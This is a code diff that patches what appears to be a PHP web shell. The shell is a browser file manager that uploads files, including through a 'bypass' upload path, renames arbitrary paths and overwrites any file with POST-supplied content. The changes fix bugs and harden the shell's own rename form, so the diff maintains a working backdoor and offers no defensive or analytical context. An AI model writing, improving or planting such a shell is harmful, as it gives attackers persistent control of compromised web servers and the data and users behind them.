@@ -97,7 +97,7 @@ function owner($file) {
 }
 
 function check_writeale($target_path) {
-    $permission = substr(sprintf("%o", file_permissions($target_path)), -4);
+    $permission = substr(sprintf("%o", @fileperms($target_path)), -4);
     if (is_writable($target_path)) {
         return "<font color='green'>" . $permission . "</font>";
     } else {
@@ -270,7 +270,7 @@ if (isset($_POST["upload_submit"])) {
         if (file_exists($target_path . "/" . $_POST["namalink"])) {
             echo "File Uploaded ! &nbsp;<font color='gold'><i>" . $target_path . "/" . $_POST["namalink"] . "</i></font><br><br>";
         } else {
-            echo "<font coloer='red'>Failed to Upload !<br><br>";
+            echo "<font color='red'>Failed to Upload !<br><br>";
         }
     } elseif (isset($_POST["bypass"])) {
         $bypassdata = $_POST["bypassdata"];
@@ -282,7 +282,7 @@ if (isset($_POST["upload_submit"])) {
         if (file_exists($target_path . "/" . $bypassnama)) {
             echo "File Uploaded ! &nbsp;<font color='gold'><i>" . $target_path . "/" . $bypassnama . "</i></font><br><br>";
         } else {
-            echo "<font coloer='red'>Failed to Upload !<br><br>";
+            echo "<font color='red'>Failed to Upload !<br><br>";
         }
     }
 }
@@ -318,21 +318,25 @@ if (isset($_GET["fileloc"])) {
         }
     }
 } elseif (isset($_GET["view"]) && $_POST["selected_option"] == "rename") {
+    $current_target = isset($_POST["path"]) ? $_POST["path"] : "";
+    $initial_name = !empty($_POST["name"]) ? $_POST["name"] : (isset($_POST["newname"]) ? $_POST["newname"] : basename($current_target));
+
     if (isset($_POST["rename_submit"])) {
-        $ren = @rename($_POST["path"], $_POST["newname"]);
+        $new_target = isset($_POST["newname"]) ? $_POST["newname"] : "";
+        if ($new_target !== "" && strpos($new_target, "/") === false && strpos($new_target, "\\") === false && $current_target !== "") {
+            $new_target = dirname($current_target) . "/" . $new_target;
+        }
+        $ren = ($current_target !== "" && $new_target !== "") ? @rename($current_target, $new_target) : false;
         if ($ren == true) {
             green("Change Name Success !");
+            $initial_name = basename($new_target);
+            $current_target = $new_target;
         } else {
             red("Change Name Failed !");
         }
     }
-    if (empty($_POST["name"])) {
-        $namaawal = $_POST["newname"];
-    } else {
-        $initial_name = $_POST["name"];
-    }
-    echo "<center>" . $_POST["path"] . "<br>";
-    echo "<form method=\"post\">\n    New Name : <input name=\"newname\" type=\"text\" class=\"up\" size=\"20\" value=\"" . $namaawal . "\" />\n    <input type=\"hidden\" name=\"path\" value=\"" . $_POST["path"] . "\">\n    <input type=\"hidden\" name=\"selected_option\" value=\"rename\">\n    <input type=\"submit\" value=\"Change\" name=\"rename_submit\" class=\"up\" style=\"cursor: pointer; border-color: #fff\"/>\n    </form>";
+    echo "<center>" . htmlspecialchars($current_target) . "<br>";
+    echo "<form method=\"post\">\n    New Name : <input name=\"newname\" type=\"text\" class=\"up\" size=\"20\" value=\"" . htmlspecialchars($initial_name) . "\" />\n    <input type=\"hidden\" name=\"name\" value=\"" . htmlspecialchars($initial_name) . "\">\n    <input type=\"hidden\" name=\"path\" value=\"" . htmlspecialchars($current_target) . "\">\n    <input type=\"hidden\" name=\"selected_option\" value=\"rename\">\n    <input type=\"submit\" value=\"Change\" name=\"rename_submit\" class=\"up\" style=\"cursor: pointer; border-color: #fff\"/>\n    </form>";
 } elseif (isset($_GET["view"]) && $_POST["selected_option"] == "edit") {
     if (isset($_POST["edit_submit"])) {
         $edit = @file_put_contents($_POST["path"], $_POST["src"]);
@@ -424,7 +428,7 @@ echo "</tr></td></table></table>";
 author();
 
 function get_permissions($file) {
-    $permission = substr(sprintf("%o", file_permissions($file)), -4);
+    $permission = substr(sprintf("%o", @fileperms($file)), -4);
     return $permission;
 }
 ?>
